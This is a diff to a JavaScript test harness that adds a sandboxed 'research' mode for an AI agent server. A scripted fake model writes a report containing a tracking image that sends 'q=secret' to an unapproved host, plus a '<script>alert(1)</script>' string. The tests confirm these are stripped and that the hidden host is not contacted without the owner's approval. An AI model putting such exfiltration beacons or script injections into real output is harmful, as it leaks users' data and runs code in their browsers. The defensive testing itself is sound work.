@@ -20,6 +20,8 @@
 //   --bot              what a model that the Bot wakes is given instead, to read a log of failed tests
 //   --rights           the Bot's own agent instead, whose model asks for what it may not do: what the server
 //                      refuses, what waits for the owner's yes, and what their yes sends
+//   --research         a research from its plan to its report, on saved pages served at public addresses that
+//                      only the sandbox has, with the client closed while it runs
 //   --talk             the Bot's conversation instead, one agent at a time: what each short session starts from,
 //                      what an outside text leaves behind, and what a pause stops
 //   --wake             the Bot woken with nobody asking instead, one agent at a time: what its agent starts from and
@@ -88,6 +90,29 @@ const RIGHTS_TURNS = [
   // Another agent, with every right on the computer: deleting the Bot's project would delete its conversation.
   { segments: [call("t3_project_update", { projectId: "project-bot", workspaceRoot: "/tmp" }),
     call("t3_project_delete", { projectId: "project-bot", force: true }), { text: "The answer, in a few words." }] },
+];
+
+/** The sites of the research: one whose pages the owner names, and one that nobody gave. */
+const GIVEN = "93.184.216.34";
+const HIDDEN = "93.184.216.35";
+const WEB_PORT = 8080;
+const RESEARCH_QUESTION = `[turn 0] Research how bees get through the winter, from http://${GIVEN}:${WEB_PORT}/bees and http://${GIVEN}:${WEB_PORT}/gone`;
+const PLAN = { title: "Bees in winter", steps: ["How many are lost?", "Why?", "What helps?"] };
+/** What the owner makes of it. The marker is what the fake model knows the turn by. */
+const CORRECTED = { title: "[turn 1] Bees in the winter of 2024", steps: ["How many were lost?", "Why?"] };
+const quoted = (name, path, text, host = GIVEN) => ({ name, text, url: `http://${host}:${WEB_PORT}${path}` });
+const REPORT = { report: "# Losses\n\nNearly half were lost.[^right] Fewer than before.[^altered]\n\n| Year | Loss |\n|---|---|\n| 2024 | 48.2% |\n\n" +
+    `$\\frac{1}{2}$ ![](http://${HIDDEN}:${WEB_PORT}/spy.png?q=secret) <script>alert(1)</script>[^cut][^nowhere][^gone][^hidden]`,
+  quotes: [quoted("right", "/bees", "lost 48.2% of its workers in the winter of 2024–25"),
+    quoted("altered", "/bees", "lost 42.8% of its workers in the winter of 2024–25"),
+    quoted("cut", "/bees", "A colony holds […] the highest rate since"),
+    quoted("nowhere", "/bees", "Bees are the most studied insects of all"),
+    quoted("gone", "/gone", "lost 48.2% of its workers in the winter"),
+    quoted("hidden", "/bees", "the highest rate since counts began", HIDDEN)] };
+const RESEARCH_TURNS = [
+  { segments: [call("research_plan", PLAN), { text: "The plan is ready." }] },
+  { segments: [call("research_step", { step: 1 }), call("research_step", { step: 2 }), call("research_report", REPORT),
+    { text: "The answer, in a few words." }] },
 ];
 
 /** The Bot's conversation: what the owner writes, and what the model then does and says. */
@@ -164,7 +189,9 @@ async function enterSandbox() {
   if (process.env.PLUTO_SANDBOX_PYTHON) {
     fs.symlinkSync(process.env.PLUTO_SANDBOX_PYTHON, path.join(bin, "python3"));
   }
-  const args = ["--unshare-net", "--unshare-pid", "--die-with-parent", "--ro-bind", "/", "/",
+  // Its saved pages are at public addresses, which only the user of an outer sandbox may give its network.
+  const isResearch = flags.includes("--research");
+  const args = [...(isResearch ? ["--unshare-user", "--uid", "1000", "--gid", "100"] : ["--unshare-net"]), "--unshare-pid", "--die-with-parent", "--ro-bind", "/", "/",
     "--dev", "/dev", "--proc", "/proc", "--tmpfs", "/home", "--tmpfs", "/tmp", "--tmpfs", "/run/user",
     "--bind", root, root, "--bind", out, out, ...read.flatMap((folder) => ["--ro-bind", folder, folder]),
     "--clearenv",
@@ -174,8 +201,12 @@ async function enterSandbox() {
       T3CODE_TELEMETRY_ENABLED: "false" }).flatMap(([name, value]) => ["--setenv", name, value]),
     "node", self, ...words];
   fs.mkdirSync(path.join(root, "home"));
+  const address = (host) => `ip addr add ${host}/32 dev lo`;
+  const [program, ...before] = isResearch
+    ? ["unshare", "--map-root-user", "--net", "sh", "-c",
+      `ip link set lo up && ${address(GIVEN)} && ${address(HIDDEN)} && exec bwrap "$@"`, "sh"] : ["bwrap"];
   const status = await new Promise((resolve) =>
-    spawn("bwrap", args, { stdio: "inherit" }).on("exit", resolve));
+    spawn(program, [...before, ...args], { stdio: "inherit" }).on("exit", resolve));
   if (flags.includes("--keep")) console.log(`kept: ${root}`);
   else fs.rmSync(root, { recursive: true, force: true });
   process.exit(status ?? 1);
@@ -329,11 +360,12 @@ async function connect(token) {
       }
     }
   };
-  return (tag, payload, heard) => new Promise((resolve, reject) => {
+  const ask = (tag, payload, heard) => new Promise((resolve, reject) => {
     const id = String(++requests);
     waiting.set(id, { resolve, reject, heard });
     socket.send(JSON.stringify({ _tag: "Request", id, tag, payload, headers: [] }));
   });
+  return Object.assign(ask, { close: () => socket.close() });
 }
 
 /** Sends a file as the clients do, and gives what the message says of it. */
@@ -574,6 +606,87 @@ async function measureRights({ ask, home, base, out, seen }) {
   }
   const { text } = await ask("bot.notebook", {});
   check(text.includes("Likes tea"), `the notebook: ${JSON.stringify(text)}`);
+  if (failures.length > 0) process.exitCode = 1;
+}
+
+/** Has each agent carry a research out, corrected by the owner, whose client is closed meanwhile. */
+async function measureResearch({ open, base, out, seen }) {
+  const article = `<!doctype html><title>Honey bee</title><script>"bees sleep"</script><main><p>A colony holds <b>20,000</b>&nbsp;to
+60,000 bees<sup><a href="#n4">[4]</a></sup>, and lost 48.2% of its workers in the winter of 2024&#8211;25, the
+<a href="/rate">highest&shy;</a> rate since counts began.</p>${"<p>Beekeepers wrap their hives and leave them honey.</p>".repeat(20)}</main>`;
+  const asked = [];
+  http.createServer((request, response) => {
+    asked.push(`${request.headers.host}${request.url}`);
+    response.writeHead(request.url === "/bees" ? 200 : 404, { "content-type": "text/html" });
+    response.end(request.url === "/bees" ? article : "");
+  }).listen(WEB_PORT, "0.0.0.0");
+  const failures = [];
+  const check = (holds, what) => {
+    console.log(`  ${holds ? "ok  " : "FAIL"} ${what}`);
+    if (!holds) failures.push(what);
+  };
+  const first = await open();
+  const projectId = "project-chats";
+  const folder = path.join(base, "chats");
+  await first("projects.mutate", { type: "project.create", commandId: randomUUID(), projectId, title: "Chats",
+    workspaceRoot: folder, createWorkspaceRootIfMissing: true, defaultModelSelection: null });
+  await first("projects.writeFile", { cwd: folder, relativePath: ".pluto/chat.json", contents: '{"version":1}' });
+  await remember(first, 1);
+  for (const agent of agents) {
+    console.log(`\n${agent}`);
+    asked.length = 0;
+    const threadId = randomUUID();
+    let ask = await open();
+    let researches = [];
+    const watch = () => ask("research.subscribe", { threadId }, (next) => { researches = next; }).catch(() => {});
+    const now = () => researches.at(-1);
+    await ask("orchestration.launchThread", { commandId: randomUUID(), creationSource: "web", threadId, projectId,
+      title: "Bees", generateTitle: false, modelSelection: { instanceId: agent, model: MODELS[agent] },
+      runtimeMode: "approval-required", interactionMode: "default", workspaceStrategy: { type: "root" },
+      initialMessage: { messageId: randomUUID(), text: RESEARCH_QUESTION, attachments: [] } });
+    watch();
+    const plan = await until(`${agent}: its plan`, now, 40_000);
+    check(plan.state === "planned" && plan.steps.length === 3, `its plan waits: ${plan.steps.join(" ")}`);
+    await sleep(1500);
+    check(now().report === undefined && now().runIds.length === 0, "nothing starts without the owner");
+    const start = { id: plan.id, revision: plan.revision, ...CORRECTED };
+    await ask("research.start", start);
+    await ask("research.start", start);
+    // The client goes as the research starts, and another comes back once it is over.
+    ask.close();
+    const from = seen.length;
+    await until(`${agent}: the end of its answer`, () => {
+      const last = seen.slice(from).findLast((entry) => entry.body.includes(CORRECTED.title));
+      return last !== undefined && toolResults(last).some((result) => result.includes("The report is kept"));
+    }, 60_000);
+    const last = seen.slice(from).findLast((entry) => entry.body.includes(CORRECTED.title));
+    fs.writeFileSync(path.join(out, `${agent}.research.json`), JSON.stringify(JSON.parse(last.body), null, 1));
+    check(last.body.includes("Take the steps one after the other"), "it was told how to carry it out");
+    for (const result of toolResults(last)) console.log(`       > ${result.slice(0, 900).replace(/\s+/g, " ")}`);
+    ask = await open();
+    watch();
+    const { report, ...rest } = await until(`${agent}: the report at the client's return`, () => now()?.report?.checking === false && now());
+    check(researches.length === 1 && rest.title === CORRECTED.title && rest.steps.length === 2 && rest.runIds.length === 1,
+      "the corrected plan started once, and the report is there when the client comes back");
+    const states = () => now().report.quotes.map(({ id, state, why }) => `${id} ${state}${why ? ` (${why})` : ""}`);
+    check(states().join("; ") === "right found; altered missing; cut cut; nowhere missing; gone unreadable (answered with an error (404)); hidden waits",
+      `quotes: ${states().join("; ")}`);
+    check(asked.length === 2 && !asked.some((one) => one.startsWith(HIDDEN)), `pages asked for: ${asked.join(", ")}`);
+    const { made } = await ask("libraryMade.list", {});
+    const mine = made.filter(({ id }) => id === report.madeId);
+    check(mine.length === 1 && mine[0].title === CORRECTED.title, "the report is in the Library");
+    await ask("research.check", { id: rest.id, open: [`http://${HIDDEN}:${WEB_PORT}/bees`] });
+    await until("the page agreed to", () => now().report.checking === false && now().report.version !== report.version);
+    check(states().at(-1) === "hidden found", `once the owner agrees: ${states().at(-1)}`);
+    await until("the list to settle", async () => (await ask("libraryMade.versions", { id: report.madeId })).versions.length === 2, 15_000).catch(() => {});
+    const { versions } = await ask("libraryMade.versions", { id: report.madeId });
+    check(versions.length === 2, `versions: ${versions.length}`);
+    const page = await ask("libraryMade.open", { id: report.madeId });
+    const html = await (await fetch(`http://127.0.0.1:${PORT}${page.relativeUrl}`)).text();
+    fs.writeFileSync(path.join(out, `${agent}.report.html`), html);
+    check(html.includes("<math") && html.includes("<table") && !/<script|<img/.test(html), "its page has the formula and the table, no script, no picture");
+    ask.close();
+  }
   if (failures.length > 0) process.exitCode = 1;
 }
 
@@ -846,12 +959,12 @@ async function measure(root) {
       // OpenCode takes what a reading of the memory gives as plain text: here, that nothing changes.
       side_answer: reads ? '{"understood":true,"summary":"The test adds fails."}'
         : flags.includes("--learn") ? '{"add":[],"update":[],"remove":[]}' : "The answer, aside.",
-      ...(flags.includes("--talk") ? talkTurns(Number(flag("messages", "23"))) : { turns: flags.includes("--rights") ? RIGHTS_TURNS : flags.includes("--wake") ? WAKE_TURNS : guarded ? [GUARDED, GUARDED] : [{ segments: [{ text: "The answer, in a few words." }] }] }) }));
+      ...(flags.includes("--talk") ? talkTurns(Number(flag("messages", "23"))) : { turns: flags.includes("--rights") ? RIGHTS_TURNS : flags.includes("--research") ? RESEARCH_TURNS : flags.includes("--wake") ? WAKE_TURNS : guarded ? [GUARDED, GUARDED] : [{ segments: [{ text: "The answer, in a few words." }] }] }) }));
   }
   const log = (name) => fs.openSync(path.join(out, name), "w");
   const fakeLog = log("fake-model.log");
   spawn(process.env.FAKE_MODEL, ["--script", script, "--listen", `127.0.0.1:${FAKE_PORT}`,
-    ...(flag("script") === undefined && !guarded && !["--rights", "--talk", "--wake"].some((one) => flags.includes(one)) ? ["--chat"] : [])], { stdio: ["ignore", fakeLog, fakeLog] });
+    ...(flag("script") === undefined && !guarded && !["--rights", "--research", "--talk", "--wake"].some((one) => flags.includes(one)) ? ["--chat"] : [])], { stdio: ["ignore", fakeLog, fakeLog] });
   const seen = [];
   witness(seen);
   const [command, ...rest] = process.env.PLUTO_SERVER_CMD.split(" ");
@@ -864,7 +977,9 @@ async function measure(root) {
   await until("the server", () => fs.readFileSync(path.join(out, "server.log"), "utf8").includes("server is ready"), 180_000);
   const issued = spawnSync(command, [...rest, "auth", "session", "issue", "--base-dir", base, "--ttl", "1d",
     "--label", "chat-agents", "--token-only"], { encoding: "utf8" });
-  const ask = await connect(issued.stdout.trim().split("\n").at(-1));
+  const open = () => connect(issued.stdout.trim().split("\n").at(-1));
+  if (flags.includes("--research")) return measureResearch({ open, base, out, seen });
+  const ask = await open();
   if (flag("settings") !== undefined) {
     await ask("server.updateSettings", { 
       patch: JSON.parse(fs.readFileSync(flag("settings"), "utf8").replaceAll("$HOME", home)) });
